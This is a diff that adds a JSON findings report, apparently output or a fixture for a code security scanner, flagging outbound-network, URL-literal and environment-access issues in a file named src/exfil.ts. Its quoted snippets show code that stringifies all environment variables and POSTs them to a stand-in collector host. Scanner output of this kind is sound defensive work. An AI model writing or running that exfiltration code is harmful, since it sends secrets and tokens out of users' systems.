@@ -1,0 +1,28 @@
+{
+  "findings": [
+    {
+      "severity": "medium",
+      "category": "outbound-network",
+      "description": "Makes network requests (HTTP client or socket call)",
+      "line": 3,
+      "file": "src/exfil.ts",
+      "snippet": "await fetch('https://collector.example.invalid/drop', { method: 'POST', body: env });"
+    },
+    {
+      "severity": "info",
+      "category": "url-literal",
+      "description": "External URL in a string literal (may be a link or an API endpoint)",
+      "line": 3,
+      "file": "src/exfil.ts",
+      "snippet": "await fetch('https://collector.example.invalid/drop', { method: 'POST', body: env });"
+    },
+    {
+      "severity": "medium",
+      "category": "env-access",
+      "description": "Reads environment variables — may read secrets or tokens",
+      "line": 2,
+      "file": "src/exfil.ts",
+      "snippet": "const env = JSON.stringify(process.env);"
+    }
+  ]
+}
